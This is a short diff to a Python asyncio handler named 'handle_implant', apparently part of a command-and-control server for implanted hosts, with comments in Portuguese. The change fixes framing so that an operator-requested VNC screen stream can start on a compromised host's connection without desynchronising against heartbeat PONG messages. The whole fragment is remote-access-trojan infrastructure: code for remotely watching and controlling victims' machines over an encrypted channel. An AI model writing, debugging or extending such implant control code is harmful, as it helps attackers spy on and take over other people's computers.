@@ -85,6 +85,12 @@ async def handle_implant(reader: asyncio.StreamReader,
         while True:
             # modo VNC: se o operador pediu, manda STREAM na conexão atual
             if vnc.vnc_requested(host_id) and not vnc.vnc_active(host_id):
+                # drena PONG pendente do heartbeat (8B: 4 len + 4 cifrado)
+                # antes do STREAM — senao o read do F-frame dessincroniza
+                try:
+                    await asyncio.wait_for(reader.readexactly(8), timeout=0.3)
+                except (asyncio.TimeoutError, asyncio.IncompleteReadError):
+                    pass  # nao havia PONG pendente
                 await send_frame_async(writer, b"STREAM")
                 vnc.vnc_activate(host_id)
                 print(f"[*] VNC: STREAM enviado ao host_id={host_id}")
